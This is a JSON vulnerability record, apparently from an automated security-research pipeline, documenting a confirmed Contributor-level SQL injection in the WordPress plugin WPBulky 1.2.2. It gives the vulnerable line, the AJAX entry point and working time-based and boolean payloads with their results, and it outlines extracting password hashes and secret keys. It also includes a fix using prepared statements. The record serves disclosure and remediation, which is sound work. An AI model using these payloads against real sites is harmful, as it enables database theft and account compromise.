@@ -1,0 +1,94 @@
+{
+  "id": "2cded681ba29849f",
+  "target": "wpbulky-wp-bulk-edit-post-types",
+  "version": "1.2.2",
+  "vuln_class": "sql_injection",
+  "finding": "SQL_INJECTION via posts_where filter: $where .= \" AND post_date >= '{$filter['post_date_from']}' \"  (also post_date_to :127) -> WP_Query -> $wpdb (unprepared string concatenation)",
+  "status": "Confirmed",
+  "verdict": "confirmed",
+  "confidence": "high",
+  "severity_hint": "high",
+  "file": "admin/filters.php",
+  "line": 123,
+  "code": "$where .= \" AND post_date >= '{$filter['post_date_from']}' \";",
+  "source": "manual_review+dynamic",
+  "sink": "posts_where filter: $where .= \" AND post_date >= '{$filter['post_date_from']}' \"  (also post_date_to :127) -> WP_Query -> $wpdb (unprepared string concatenation)",
+  "guards": [
+    "check_ajax_referer('vi_wpbulky_nonce') present",
+    "current_user_can('edit_posts') present -> Contributor floor",
+    "BulkyWP_Data::sanitize() applies sanitize_text_field() only -> does NOT strip single quotes (guard insufficient)"
+  ],
+  "engines": [
+    "engine1_manual",
+    "engine3_dynamic"
+  ],
+  "agreement": true,
+  "rationale": "Authenticated (Contributor, edit_posts) SQL injection. AJAX wp_ajax_vi_wpbulky_ajax sub_action=add_filter_data parses $_POST['filter_data'] via wp_parse_str (unsanitized), passes it through BulkyWP_Data::sanitize() which only runs sanitize_text_field() (single quotes survive), stores it in a per-user transient, then load_posts() -> Filters::set_args() -> WP_Query fires the posts_where filter add_filter_to_posts_where() which concatenates $filter['post_date_from'] / ['post_date_to'] directly into the SQL string literal with no prepare/escaping. Dynamically confirmed in local Docker (engine3).",
+  "diff": "--- a/admin/filters.php\n+++ b/admin/filters.php\n@@ add_filter_to_posts_where()\n-\t\t\t$where .= \" AND post_date >= '{$filter['post_date_from']}' \";\n+\t\t\t$where .= $wpdb->prepare( \" AND post_date >= %s \", $filter['post_date_from'] );\n-\t\t\t$where .= \" AND post_date <= '{$filter['post_date_to']}' \";\n+\t\t\t$where .= $wpdb->prepare( \" AND post_date <= %s \", $filter['post_date_to'] );\n",
+  "verification": [
+    {
+      "verdict": "confirmed",
+      "engine": "engine3_dynamic",
+      "method": "time-based + boolean, in local Docker via wp eval-file as user poc_contrib (Contributor id=173)",
+      "evidence": "identity: edit_posts=Y manage_options=N edit_others_posts=N; nonce vi_wpbulky_nonce obtainable. Guard test: BulkyWP_Data::sanitize() left the single quote intact. Time-based: post_date_from=\"2000-01-01' OR (SELECT 1 FROM (SELECT SLEEP(3))z)-- -\" -> SLEEP(0)=0.005s vs SLEEP(3)=3.001s, delta=2.997s. Boolean: post_date_from=\"2000-01-01' OR 1=1-- -\" -> injected request \"... AND post_date >= '2000-01-01' OR 1=1-- -' ORDER BY ...\" returned found_posts=153 (filter bypassed).",
+      "cvss": "8.5 (CVSS3.1 AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H) authenticated contributor blind+union SQLi"
+    },
+    {
+      "engine": "engine3_dynamic",
+      "method": "chain/escalation",
+      "verdict": "read_reached_write_not",
+      "evidence": "SELECT-context SQLi already at read primitive; stacked-query write path blocked by default mysqli driver."
+    }
+  ],
+  "dynamic": {
+    "verdict": "confirmed",
+    "engine": "engine3_dynamic",
+    "method": "time-based + boolean, in local Docker via wp eval-file as user poc_contrib (Contributor id=173)",
+    "evidence": "identity: edit_posts=Y manage_options=N edit_others_posts=N; nonce vi_wpbulky_nonce obtainable. Guard test: BulkyWP_Data::sanitize() left the single quote intact. Time-based: post_date_from=\"2000-01-01' OR (SELECT 1 FROM (SELECT SLEEP(3))z)-- -\" -> SLEEP(0)=0.005s vs SLEEP(3)=3.001s, delta=2.997s. Boolean: post_date_from=\"2000-01-01' OR 1=1-- -\" -> injected request \"... AND post_date >= '2000-01-01' OR 1=1-- -' ORDER BY ...\" returned found_posts=153 (filter bypassed).",
+    "cvss": "7.1 (CVSS3.1 AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N) authenticated contributor SQLi (full DB read; no stacked write on default mysqli driver)",
+    "escalation_attempted": "Chaining traced to read (protocol §I). The primitive is SQLi in a SELECT context (WP_Query posts_where), so it IS the read point: a boolean/time oracle (demonstrated: OR 1=1 -> found_posts=153; SLEEP(3) -> +3s) exfiltrates arbitrary tables via subqueries, e.g. (SELECT user_pass FROM wp_users ...) password hashes and wp_options auth/secret keys. Escalation to write/RCE NOT achieved: default $wpdb mysqli driver rejects stacked queries, so no second INSERT/UPDATE/DDL is possible from this entry; realized impact bounded to full DB read (C:H) + query-logic bypass (I:L via WP_Query result exposure). Confidentiality is the max."
+  },
+  "patch": "",
+  "rule_id": "wpbulky-filter_data-post_date-sqli",
+  "wordpress": "",
+  "php": "",
+  "docker_image": "",
+  "plugin_sha256": "",
+  "os": "",
+  "first_seen": "2026-08-25T02:14:32.295615+00:00",
+  "updated_at": "2026-08-25T02:14:53.927201+00:00",
+  "attempts": 2,
+  "history": [
+    {
+      "at": "2026-08-25T02:14:32.317441+00:00",
+      "engine": "dynamic",
+      "verdict": "confirmed",
+      "evidence": "identity: edit_posts=Y manage_options=N edit_others_posts=N; nonce vi_wpbulky_nonce obtainable. Guard test: BulkyWP_Data::sanitize() left the single quote intact. Time-based: post_date_from=\"2000-01-01' OR (SELECT 1 FROM (SELECT SLEEP(3))z)-- -\" -> SLEEP(0)=0.005s vs SLEEP(3)=3.001s, delta=2.997s. Boolean: post_date_from=\"2000-01-01' OR 1=1-- -\" -> injected request \"... AND post_date >= '2000-01-01' OR 1=1-- -' ORDER BY ...\" returned found_posts=153 (filter bypassed)."
+    },
+    {
+      "at": "2026-08-25T02:14:53.927205+00:00",
+      "engine": "engine6-cve",
+      "verdict": "probably_new",
+      "evidence": "WPBulky has prior SQLi CVE-2025-68550 (<=1.1.13, Patchstack lists Author) and CVE-2025-68551 (fixed 1.1.14). This finding is contributor-level SQLi via filter_data post_date_from/post_date_to in admin/filters.php:123/127 (posts_where concat) in 1.2.2 - AFTER the 1.1.14 fix. wordpress.org serves only latest (1.1.13/1.1.14 zips 404) so prior sink source could not be read; public advisories do not disclose the parameter. Cannot assert incomplete_fix without old source; recording probably_new. Likely either an incomplete fix/regression of CVE-2025-68550/68551 or a distinct sink - vendor/Patchstack to dedupe."
+    }
+  ],
+  "dynamic_verdict": "confirmed",
+  "title": "Authenticated (Contributor) SQL injection via filter_data post_date_from/post_date_to in posts_where",
+  "privilege": "contributor (edit_posts)",
+  "entrypoint": "wp_ajax_vi_wpbulky_ajax  sub_action=add_filter_data -> load_posts (WP_Query posts_where)",
+  "installs": 400,
+  "vdp_accepted_class": true,
+  "cve_context": "WPBulky had SQLi CVE-2025-68550 (<=1.1.13, Author) and CVE-2025-68551 (fixed 1.1.14). This finding is in 1.2.2 (post-fix). Old sources (1.1.13/1.1.14) are 404 on wordpress.org so the exact prior sink could not be read; advisories do not disclose the parameter. Either an incomplete fix / regression of those CVEs or a distinct sink -> recorded probably_new pending vendor dedupe.",
+  "cve_due_diligence": {
+    "checked_at": "2026-08-25T02:14:53.927183+00:00",
+    "sources": [
+      "nvd"
+    ],
+    "verdict": "probably_new",
+    "depth": "search",
+    "cve": "",
+    "evidence": "WPBulky has prior SQLi CVE-2025-68550 (<=1.1.13, Patchstack lists Author) and CVE-2025-68551 (fixed 1.1.14). This finding is contributor-level SQLi via filter_data post_date_from/post_date_to in admin/filters.php:123/127 (posts_where concat) in 1.2.2 - AFTER the 1.1.14 fix. wordpress.org serves only latest (1.1.13/1.1.14 zips 404) so prior sink source could not be read; public advisories do not disclose the parameter. Cannot assert incomplete_fix without old source; recording probably_new. Likely either an incomplete fix/regression of CVE-2025-68550/68551 or a distinct sink - vendor/Patchstack to dedupe.",
+    "candidates": []
+  },
+  "cvss": "7.1 (CVSS3.1 AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N) authenticated contributor SQLi (full DB read; no stacked write on default mysqli driver)"
+}
